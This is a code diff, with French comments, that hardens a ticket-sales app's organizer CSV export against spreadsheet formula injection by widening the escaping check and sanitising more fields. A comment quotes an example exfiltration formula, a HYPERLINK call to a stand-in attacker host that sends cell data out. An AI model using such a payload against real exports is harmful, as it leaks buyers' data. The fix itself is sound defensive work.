@@ -12,14 +12,14 @@ import { encryptPayoutDetails } from "../lib/payoutEncryption.js";
 
 const router = express.Router();
 
-// Neutralise l'injection de formule dans les exports CSV (=, +, -, @ en tête de cellule) :
+// Neutralise l'injection de formule dans les exports CSV (=, +, -, @, tabulation ou retour chariot en tête de cellule) :
 // buyer_name/buyer_email viennent de l'acheteur (checkout invité, non restreint), donc un
 // nom du type =HYPERLINK("http://attaquant.tld/steal?d="&A1) pourrait s'exécuter dans le
 // tableur de l'organisateur qui ouvre l'export. Le préfixe apostrophe force Excel/Sheets à
 // traiter la cellule comme du texte littéral plutôt que comme une formule.
 function csvSafeCell(value: unknown): string {
   const str = String(value ?? "");
-  const sanitized = /^[=+\-@]/.test(str) ? `'${str}` : str;
+  const sanitized = /^[=+\-@\t\r]/.test(str) ? `'${str}` : str;
   return `"${sanitized.replace(/"/g, '""')}"`;
 }
 
@@ -73,15 +73,15 @@ router.get("/api/organizer/export", requireRole("organizer", "admin"), async (re
     ].join(",");
 
     const rows = matchedTickets.map((t: any) => [
-      t.transaction_ref || t.transactionRef || "",
-      t.purchase_date || t.purchaseDate || "",
+      csvSafeCell(t.transaction_ref || t.transactionRef || ""),
+      csvSafeCell(t.purchase_date || t.purchaseDate || ""),
       csvSafeCell(t.event_title || t.eventTitle || ""),
       csvSafeCell(t.buyer_name || t.buyerName || ""),
       csvSafeCell(t.buyer_email || t.buyerEmail || ""),
       t.quantity || 1,
-      t.tier || "standard",
-      t.price_paid || t.pricePaid || 0,
-      t.payment_status || t.paymentStatus || "paid"
+      csvSafeCell(t.tier || "standard"),
+      Number(t.price_paid ?? t.pricePaid ?? 0) || 0,
+      csvSafeCell(t.payment_status || t.paymentStatus || "paid")
     ].join(","));
 
     const csvData = [header, ...rows].join("\n");
